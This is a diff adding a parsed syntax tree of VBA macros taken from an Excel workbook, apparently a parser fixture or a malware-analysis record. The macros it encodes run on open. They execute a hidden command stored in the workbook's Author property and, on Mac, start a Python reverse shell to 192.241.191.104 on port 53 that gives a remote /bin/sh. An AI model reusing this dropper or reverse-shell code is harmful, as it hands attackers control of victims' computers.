@@ -1,0 +1,573 @@
+case: 40c414fd75de6def664b3e953313125fc5e05628b6a2e07ded7634dc4f884666
+modules:
+- path: scripts/40c414fd75de6def664b3e953313125fc5e05628b6a2e07ded7634dc4f884666/Module1.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Module1"'
+    - type: procedure
+      procedure:
+        line: 2
+        end_line: 4
+        name: Auto_Open
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 3
+          kind:
+            type: call
+            callee:
+              source: winshell
+              kind:
+                type: identifier
+                name: winshell
+            args: []
+            explicit_call: true
+    - type: procedure
+      procedure:
+        line: 6
+        end_line: 8
+        name: AutoOpen
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 7
+          kind:
+            type: call
+            callee:
+              source: winshell
+              kind:
+                type: identifier
+                name: winshell
+            args: []
+            explicit_call: true
+    - type: procedure
+      procedure:
+        line: 10
+        end_line: 26
+        name: winshell
+        kind: function
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: Object
+        body:
+        - line: 11
+          kind:
+            type: on_error
+            mode:
+              type: go_to
+              target: ErrorHandler
+        - line: 12
+          kind:
+            type: call
+            callee:
+              source: Err.Clear
+              kind:
+                type: member
+                target:
+                  source: Err
+                  kind:
+                    type: identifier
+                    name: Err
+                member: Clear
+            args: []
+            explicit_call: false
+        - line: 15
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: ps
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 16
+          kind:
+            type: assignment
+            target:
+              source: ps
+              kind:
+                type: identifier
+                name: ps
+            value:
+              source: ActiveWorkbook.BuiltinDocumentProperties("Author").Value
+              kind:
+                type: member
+                target:
+                  source: ActiveWorkbook.BuiltinDocumentProperties("Author")
+                  kind:
+                    type: call
+                    callee:
+                      source: ActiveWorkbook.BuiltinDocumentProperties
+                      kind:
+                        type: member
+                        target:
+                          source: ActiveWorkbook
+                          kind:
+                            type: identifier
+                            name: ActiveWorkbook
+                        member: BuiltinDocumentProperties
+                    args:
+                    - name: null
+                      value:
+                        source: '"Author"'
+                        kind:
+                          type: literal
+                          literal: string
+                          value: Author
+                member: Value
+            set: false
+            explicit_let: false
+        - line: 17
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: Obj
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Object
+              value: null
+        - line: 18
+          kind:
+            type: assignment
+            target:
+              source: Obj
+              kind:
+                type: identifier
+                name: Obj
+            value:
+              source: CreateObject("WScript.Shell")
+              kind:
+                type: call
+                callee:
+                  source: CreateObject
+                  kind:
+                    type: identifier
+                    name: CreateObject
+                args:
+                - name: null
+                  value:
+                    source: '"WScript.Shell"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: WScript.Shell
+            set: true
+            explicit_let: false
+        - line: 19
+          kind:
+            type: call
+            callee:
+              source: Obj.Run
+              kind:
+                type: member
+                target:
+                  source: Obj
+                  kind:
+                    type: identifier
+                    name: Obj
+                member: Run
+            args:
+            - source: ps
+              kind:
+                type: identifier
+                name: ps
+            - source: '0'
+              kind:
+                type: literal
+                literal: number
+                value: '0'
+            explicit_call: false
+        - line: 22
+          kind:
+            type: label
+            name: ErrorHandler
+        - line: 23
+          kind:
+            type: call
+            callee:
+              source: macshell
+              kind:
+                type: identifier
+                name: macshell
+            args: []
+            explicit_call: false
+        - line: 25
+          kind:
+            type: assignment
+            target:
+              source: Application.DisplayAlerts
+              kind:
+                type: member
+                target:
+                  source: Application
+                  kind:
+                    type: identifier
+                    name: Application
+                member: DisplayAlerts
+            value:
+              source: 'False'
+              kind:
+                type: literal
+                literal: boolean
+                value: 'False'
+            set: false
+            explicit_let: false
+    - type: procedure
+      procedure:
+        line: 28
+        end_line: 34
+        name: macshell
+        kind: function
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 29
+          kind:
+            type: on_error
+            mode:
+              type: resume_next
+        - line: 30
+          kind:
+            type: call
+            callee:
+              source: Err.Clear
+              kind:
+                type: member
+                target:
+                  source: Err
+                  kind:
+                    type: identifier
+                    name: Err
+                member: Clear
+            args: []
+            explicit_call: false
+        - line: 32
+          kind:
+            type: assignment
+            target:
+              source: scriptToRun
+              kind:
+                type: identifier
+                name: scriptToRun
+            value:
+              source: '"do shell script ""python -c ''import urllib2,socket,subprocess,os; s=socket.socket(socket.AF_INET,socket.SOCK_STREAM); s.connect((\""192.241.191.104\"",53)); os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\""/bin/sh\"",\""-i\""]);'' &"""'
+              kind:
+                type: literal
+                literal: string
+                value: do shell script "python -c 'import urllib2,socket,subprocess,os; s=socket.socket(socket.AF_INET,socket.SOCK_STREAM); s.connect((\"192.241.191.104\",53)); os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/sh\",\"-i\"]);' &"
+            set: false
+            explicit_let: false
+        - line: 33
+          kind:
+            type: assignment
+            target:
+              source: res
+              kind:
+                type: identifier
+                name: res
+            value:
+              source: MacScript(scriptToRun)
+              kind:
+                type: call
+                callee:
+                  source: MacScript
+                  kind:
+                    type: identifier
+                    name: MacScript
+                args:
+                - name: null
+                  value:
+                    source: scriptToRun
+                    kind:
+                      type: identifier
+                      name: scriptToRun
+            set: false
+            explicit_let: false
+    diagnostics: []
+  expressions:
+  - line: 3
+    context: call.callee
+    expression:
+      source: winshell
+      kind:
+        type: identifier
+        name: winshell
+  - line: 7
+    context: call.callee
+    expression:
+      source: winshell
+      kind:
+        type: identifier
+        name: winshell
+  - line: 12
+    context: call.callee
+    expression:
+      source: Err.Clear
+      kind:
+        type: member
+        target:
+          source: Err
+          kind:
+            type: identifier
+            name: Err
+        member: Clear
+  - line: 16
+    context: assignment.target
+    expression:
+      source: ps
+      kind:
+        type: identifier
+        name: ps
+  - line: 16
+    context: assignment.value
+    expression:
+      source: ActiveWorkbook.BuiltinDocumentProperties("Author").Value
+      kind:
+        type: member
+        target:
+          source: ActiveWorkbook.BuiltinDocumentProperties("Author")
+          kind:
+            type: call
+            callee:
+              source: ActiveWorkbook.BuiltinDocumentProperties
+              kind:
+                type: member
+                target:
+                  source: ActiveWorkbook
+                  kind:
+                    type: identifier
+                    name: ActiveWorkbook
+                member: BuiltinDocumentProperties
+            args:
+            - name: null
+              value:
+                source: '"Author"'
+                kind:
+                  type: literal
+                  literal: string
+                  value: Author
+        member: Value
+  - line: 18
+    context: assignment.target
+    expression:
+      source: Obj
+      kind:
+        type: identifier
+        name: Obj
+  - line: 18
+    context: assignment.value
+    expression:
+      source: CreateObject("WScript.Shell")
+      kind:
+        type: call
+        callee:
+          source: CreateObject
+          kind:
+            type: identifier
+            name: CreateObject
+        args:
+        - name: null
+          value:
+            source: '"WScript.Shell"'
+            kind:
+              type: literal
+              literal: string
+              value: WScript.Shell
+  - line: 19
+    context: call.callee
+    expression:
+      source: Obj.Run
+      kind:
+        type: member
+        target:
+          source: Obj
+          kind:
+            type: identifier
+            name: Obj
+        member: Run
+  - line: 19
+    context: call.arg
+    expression:
+      source: ps
+      kind:
+        type: identifier
+        name: ps
+  - line: 19
+    context: call.arg
+    expression:
+      source: '0'
+      kind:
+        type: literal
+        literal: number
+        value: '0'
+  - line: 23
+    context: call.callee
+    expression:
+      source: macshell
+      kind:
+        type: identifier
+        name: macshell
+  - line: 25
+    context: assignment.target
+    expression:
+      source: Application.DisplayAlerts
+      kind:
+        type: member
+        target:
+          source: Application
+          kind:
+            type: identifier
+            name: Application
+        member: DisplayAlerts
+  - line: 25
+    context: assignment.value
+    expression:
+      source: 'False'
+      kind:
+        type: literal
+        literal: boolean
+        value: 'False'
+  - line: 30
+    context: call.callee
+    expression:
+      source: Err.Clear
+      kind:
+        type: member
+        target:
+          source: Err
+          kind:
+            type: identifier
+            name: Err
+        member: Clear
+  - line: 32
+    context: assignment.target
+    expression:
+      source: scriptToRun
+      kind:
+        type: identifier
+        name: scriptToRun
+  - line: 32
+    context: assignment.value
+    expression:
+      source: '"do shell script ""python -c ''import urllib2,socket,subprocess,os; s=socket.socket(socket.AF_INET,socket.SOCK_STREAM); s.connect((\""192.241.191.104\"",53)); os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\""/bin/sh\"",\""-i\""]);'' &"""'
+      kind:
+        type: literal
+        literal: string
+        value: do shell script "python -c 'import urllib2,socket,subprocess,os; s=socket.socket(socket.AF_INET,socket.SOCK_STREAM); s.connect((\"192.241.191.104\",53)); os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/sh\",\"-i\"]);' &"
+  - line: 33
+    context: assignment.target
+    expression:
+      source: res
+      kind:
+        type: identifier
+        name: res
+  - line: 33
+    context: assignment.value
+    expression:
+      source: MacScript(scriptToRun)
+      kind:
+        type: call
+        callee:
+          source: MacScript
+          kind:
+            type: identifier
+            name: MacScript
+        args:
+        - name: null
+          value:
+            source: scriptToRun
+            kind:
+              type: identifier
+              name: scriptToRun
+- path: scripts/40c414fd75de6def664b3e953313125fc5e05628b6a2e07ded7634dc4f884666/Sheet1.cls
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Sheet1"'
+    - type: attribute
+      line: 2
+      name: VB_Base
+      value: '"0{00020820-0000-0000-C000-000000000046}"'
+    - type: attribute
+      line: 3
+      name: VB_GlobalNameSpace
+      value: 'False'
+    - type: attribute
+      line: 4
+      name: VB_Creatable
+      value: 'False'
+    - type: attribute
+      line: 5
+      name: VB_PredeclaredId
+      value: 'True'
+    - type: attribute
+      line: 6
+      name: VB_Exposed
+      value: 'True'
+    - type: attribute
+      line: 7
+      name: VB_TemplateDerived
+      value: 'False'
+    - type: attribute
+      line: 8
+      name: VB_Customizable
+      value: 'True'
+    diagnostics: []
+  expressions: []
+- path: scripts/40c414fd75de6def664b3e953313125fc5e05628b6a2e07ded7634dc4f884666/ThisWorkbook.cls
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"ThisWorkbook"'
+    - type: attribute
+      line: 2
+      name: VB_Base
+      value: '"0{00020819-0000-0000-C000-000000000046}"'
+    - type: attribute
+      line: 3
+      name: VB_GlobalNameSpace
+      value: 'False'
+    - type: attribute
+      line: 4
+      name: VB_Creatable
+      value: 'False'
+    - type: attribute
+      line: 5
+      name: VB_PredeclaredId
+      value: 'True'
+    - type: attribute
+      line: 6
+      name: VB_Exposed
+      value: 'True'
+    - type: attribute
+      line: 7
+      name: VB_TemplateDerived
+      value: 'False'
+    - type: attribute
+      line: 8
+      name: VB_Customizable
+      value: 'True'
+    diagnostics: []
+  expressions: []
